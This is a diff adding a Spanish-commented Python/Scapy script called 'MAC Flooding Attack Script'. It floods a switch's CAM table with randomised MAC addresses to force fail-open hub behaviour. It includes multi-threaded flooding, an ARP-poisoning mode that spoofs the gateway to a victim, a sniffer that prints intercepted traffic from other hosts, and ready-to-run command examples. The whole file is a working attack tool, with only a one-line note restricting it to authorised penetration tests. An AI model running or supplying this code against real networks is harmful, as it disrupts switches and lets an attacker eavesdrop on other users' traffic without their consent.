@@ -1,0 +1,326 @@
+#!/usr/bin/env python3
+"""
+MAC Flooding Attack Script
+Satura la tabla CAM de switches para forzar modo hub (fail-open).
+Uso exclusivo para pruebas de penetración autorizadas.
+"""
+
+from scapy.all import *
+import argparse
+import sys
+import random
+import time
+import threading
+from datetime import datetime
+
+class MACFlooder:
+    def __init__(self, interface, target_ip=None, packet_rate=1000, verbose=True):
+        self.interface = interface
+        self.target_ip = target_ip or self._get_network_ip()
+        self.packet_rate = packet_rate  # paquetes por segundo
+        self.verbose = verbose
+        self.packet_count = 0
+        self.unique_macs = set()
+        self.running = True
+        self.lock = threading.Lock()
+        
+        # Prefijos MAC válidos para parecer legítimo
+        self.mac_prefixes = [
+            "00:0c:29", "00:50:56", "08:00:27",  # Virtualización
+            "00:1b:21", "00:1c:42", "00:26:bb",  # Intel, Apple
+            "00:24:d7", "00:11:22", "00:33:44",  # Varios fabricantes
+            "00:00:5e",  # IANA (Virtual)
+            "52:54:00", "de:ad:be", "ca:fe:ba",  # QEMU, aleatorios
+        ]
+
+    def _get_network_ip(self):
+        """Obtiene una IP en el rango de la red local"""
+        try:
+            # Intentar obtener IP de la interfaz
+            ip = get_if_addr(self.interface)
+            if ip and ip != "0.0.0.0":
+                # Usar broadcast de red
+                return ip.rsplit('.', 1)[0] + ".255"
+        except:
+            pass
+        return "255.255.255.255"
+
+    def generate_random_mac(self):
+        """Genera una MAC aleatoria realista"""
+        prefix = random.choice(self.mac_prefixes)
+        return f"{prefix}:{random.randint(0,255):02x}:{random.randint(0,255):02x}:{random.randint(0,255):02x}"
+
+    def generate_mac_sequential(self, index):
+        """Genera MACs secuenciales (más rápido, menos aleatorio)"""
+        # Usar prefijo fijo y variar los últimos 3 bytes
+        return f"00:0c:29:{(index >> 16) & 0xFF:02x}:{(index >> 8) & 0xFF:02x}:{index & 0xFF:02x}"
+
+    def create_flood_packet(self, src_mac=None, dst_mac=None):
+        """Crea un paquete para inundar la tabla CAM"""
+        if src_mac is None:
+            src_mac = self.generate_random_mac()
+        if dst_mac is None:
+            # MAC de destino aleatoria o broadcast
+            dst_mac = random.choice([
+                "ff:ff:ff:ff:ff:ff",  # Broadcast
+                "01:00:5e:00:00:01",  # Multicast
+                self.generate_random_mac()  # Unicast aleatorio
+            ])
+        
+        # Crear paquete Ethernet/IP
+        pkt = Ether(src=src_mac, dst=dst_mac) / \
+              IP(src=self._random_ip(), dst=self._random_ip()) / \
+              UDP(sport=random.randint(1024, 65535), dport=random.randint(1024, 65535)) / \
+              Raw(load=b"X" * random.randint(64, 256))
+        
+        return pkt, src_mac
+
+    def _random_ip(self):
+        """Genera IP privada aleatoria"""
+        return f"10.{random.randint(0,255)}.{random.randint(0,255)}.{random.randint(1,254)}"
+
+    def flood_single_thread(self):
+        """Modo single-thread: envío básico"""
+        print(f"[*] Iniciando MAC Flooding (Single Thread)")
+        print(f"[*] Interfaz: {self.interface}")
+        print(f"[*] Target: {self.target_ip}")
+        print(f"[*] Presiona Ctrl+C para detener...\n")
+        
+        delay = 1.0 / self.packet_rate if self.packet_rate > 0 else 0
+        
+        while self.running:
+            try:
+                pkt, mac = self.create_flood_packet()
+                sendp(pkt, iface=self.interface, verbose=0)
+                
+                with self.lock:
+                    self.packet_count += 1
+                    self.unique_macs.add(mac)
+                
+                if self.verbose and self.packet_count % 100 == 0:
+                    print(f"[+] Paquetes: {self.packet_count} | MACs únicas: {len(self.unique_macs)}")
+                
+                if delay > 0:
+                    time.sleep(delay)
+                    
+            except Exception as e:
+                if self.verbose:
+                    print(f"[-] Error: {e}")
+
+    def flood_multi_thread(self, threads=4):
+        """Modo multi-thread: mayor velocidad"""
+        print(f"[*] Iniciando MAC Flooding ({threads} threads)")
+        print(f"[*] Interfaz: {self.interface}")
+        print(f"[*] Target: {self.target_ip}")
+        print(f"[*] Rate objetivo: ~{self.packet_rate * threads} pps")
+        print(f"[*] Presiona Ctrl+C para detener...\n")
+        
+        def worker(thread_id):
+            base_index = thread_id * 1000000
+            delay = 1.0 / self.packet_rate if self.packet_rate > 0 else 0
+            
+            while self.running:
+                try:
+                    # Usar índice secuencial para velocidad
+                    mac = self.generate_mac_sequential(base_index)
+                    base_index += 1
+                    
+                    pkt = Ether(src=mac, dst="ff:ff:ff:ff:ff:ff") / \
+                          IP(src=self._random_ip(), dst=self.target_ip) / \
+                          UDP(sport=12345, dport=53)
+                    
+                    sendp(pkt, iface=self.interface, verbose=0)
+                    
+                    with self.lock:
+                        self.packet_count += 1
+                        self.unique_macs.add(mac)
+                    
+                    if self.verbose and thread_id == 0 and self.packet_count % 500 == 0:
+                        print(f"[+] Paquetes: {self.packet_count} | "
+                              f"MACs únicas: {len(self.unique_macs)} | "
+                              f"Rate: ~{self.packet_rate * threads}/s")
+                    
+                    if delay > 0:
+                        time.sleep(delay)
+                        
+                except Exception as e:
+                    pass
+        
+        # Iniciar threads
+        thread_list = []
+        for i in range(threads):
+            t = threading.Thread(target=worker, args=(i,))
+            t.daemon = True
+            t.start()
+            thread_list.append(t)
+        
+        # Esperar
+        try:
+            while self.running:
+                time.sleep(1)
+        except KeyboardInterrupt:
+            pass
+
+    def flood_arp_poison_combo(self):
+        """
+        Combo: MAC Flooding + ARP poisoning
+        Más efectivo para capturar tráfico específico
+        """
+        print(f"[*] Iniciando MAC Flooding + ARP Combo")
+        print(f"[*] Interfaz: {self.interface}")
+        print(f"[*] Presiona Ctrl+C para detener...\n")
+        
+        victim_ip = self.target_ip or "192.168.1.100"
+        gateway_ip = ".".join(victim_ip.split(".")[:3]) + ".1"
+        
+        counter = 0
+        while self.running:
+            # Alternar entre flooding y ARP
+            if counter % 10 == 0:
+                # ARP spoof ocasional
+                fake_mac = self.generate_random_mac()
+                arp_pkt = Ether(src=fake_mac, dst="ff:ff:ff:ff:ff:ff") / \
+                         ARP(op=2,  # is-at (response)
+                             psrc=gateway_ip,
+                             pdst=victim_ip,
+                             hwsrc=fake_mac,
+                             hwdst="ff:ff:ff:ff:ff:ff")
+                sendp(arp_pkt, iface=self.interface, verbose=0)
+            
+            # MAC flooding continuo
+            pkt, mac = self.create_flood_packet()
+            sendp(pkt, iface=self.interface, verbose=0)
+            
+            with self.lock:
+                self.packet_count += 1
+                self.unique_macs.add(mac)
+            
+            if self.verbose and self.packet_count % 1000 == 0:
+                print(f"[+] Paquetes: {self.packet_count} | "
+                      f"MACs únicas: {len(self.unique_macs)}")
+            
+            counter += 1
+            time.sleep(0.001)  # 1000 pps aprox
+
+    def monitor_cam_table(self):
+        """Monitorea el estado del ataque (requiere SNMP o acceso al switch)"""
+        print("[*] Monitoreando (modo pasivo)...")
+        print("[*] Cuando el switch esté lleno, verás tráfico de otras VLANs/ports")
+        
+        def packet_handler(pkt):
+            if IP in pkt:
+                src = pkt[IP].src
+                dst = pkt[IP].dst
+                if src != get_if_addr(self.interface):
+                    print(f"[!] TRÁFICO CAPTURADO: {src} -> {dst} | "
+                          f"MAC Src: {pkt[Ether].src}")
+        
+        sniff(iface=self.interface, prn=packet_handler, store=0)
+
+    def run(self, mode="fast", threads=4):
+        """Ejecuta el ataque según el modo seleccionado"""
+        try:
+            if mode == "single":
+                self.flood_single_thread()
+            elif mode == "fast":
+                self.flood_multi_thread(threads)
+            elif mode == "combo":
+                self.flood_arp_poison_combo()
+            elif mode == "monitor":
+                self.monitor_cam_table()
+            else:
+                print(f"[-] Modo desconocido: {mode}")
+        except KeyboardInterrupt:
+            self.stop()
+
+    def stop(self):
+        """Detiene el ataque y muestra estadísticas"""
+        self.running = False
+        time.sleep(0.5)
+        
+        print(f"\n\n{'='*60}")
+        print(f"ATAQUE MAC FLOODING DETENIDO")
+        print(f"{'='*60}")
+        print(f"Total de paquetes enviados: {self.packet_count}")
+        print(f"Direcciones MAC únicas generadas: {len(self.unique_macs)}")
+        print(f"Interfaz utilizada: {self.interface}")
+        print(f"Hora de finalización: {datetime.now().strftime('%Y-%m-%d %H:%M:%S')}")
+        print(f"{'='*60}")
+        print(f"\n[*] Si el ataque fue exitoso, el switch debería estar")
+        print(f"    en modo 'fail-open' comportándose como un hub.")
+
+def check_root():
+    """Verifica privilegios de root"""
+    if os.geteuid() != 0:
+        print("[-] Este script requiere privilegios de root")
+        print("    Ejecuta: sudo python3 mac_flood.py ...")
+        sys.exit(1)
+
+def main():
+    parser = argparse.ArgumentParser(
+        description='MAC Flooding Attack - Inunda la tabla CAM del switch',
+        formatter_class=argparse.RawDescriptionHelpFormatter,
+        epilog="""
+Modos de operación:
+  single   : Un solo thread, modo básico
+  fast     : Multi-thread, máxima velocidad (default)
+  combo    : MAC flooding + ARP poisoning combinado
+  monitor  : Solo escucha tráfico (después de saturar)
+
+Ejemplos:
+  # Ataque rápido básico
+  sudo python3 mac_flood.py -i eth0
+  
+  # Ataque veloz con 8 threads
+  sudo python3 mac_flood.py -i eth0 -m fast -t 8
+  
+  # Combo ARP + MAC flood
+  sudo python3 mac_flood.py -i eth0 -m combo -T 192.168.1.1
+  
+  # Monitorear tráfico capturado
+  sudo python3 mac_flood.py -i eth0 -m monitor
+        """
+    )
+    
+    parser.add_argument('-i', '--interface', required=True,
+                       help='Interfaz de red (ej: eth0, eth1)')
+    parser.add_argument('-m', '--mode', choices=['single', 'fast', 'combo', 'monitor'],
+                       default='fast', help='Modo de ataque (default: fast)')
+    parser.add_argument('-t', '--threads', type=int, default=4,
+                       help='Número de threads para modo fast (default: 4)')
+    parser.add_argument('-r', '--rate', type=int, default=1000,
+                       help='Paquetes por segundo por thread (default: 1000)')
+    parser.add_argument('-T', '--target', default=None,
+                       help='IP objetivo para combo/monitor (ej: gateway)')
+    parser.add_argument('-q', '--quiet', action='store_true',
+                       help='Modo silencioso')
+    
+    args = parser.parse_args()
+    
+    # Verificar root
+    check_root()
+    
+    # Verificar interfaz
+    if args.interface not in get_if_list():
+        print(f"[-] Interfaz {args.interface} no encontrada")
+        print(f"    Disponibles: {', '.join(get_if_list())}")
+        sys.exit(1)
+    
+    # Banner
+    print(f"""
+{'='*60}
+  MAC FLOODING ATTACK
+{'='*60}
+  Interfaz:    {args.interface}
+  Modo:        {args.mode}
+  Target IP:   {args.target or 'Auto'}
+  Inicio:      {datetime.now().strftime('%Y-%m-%d %H:%M:%S')}
+{'='*60}
+    """)
+    
+    # Iniciar
+    flooder = MACFlooder(args.interface, args.target, args.rate, not args.quiet)
+    flooder.run(args.mode, args.threads)
+
+if __name__ == "__main__":
+    main()
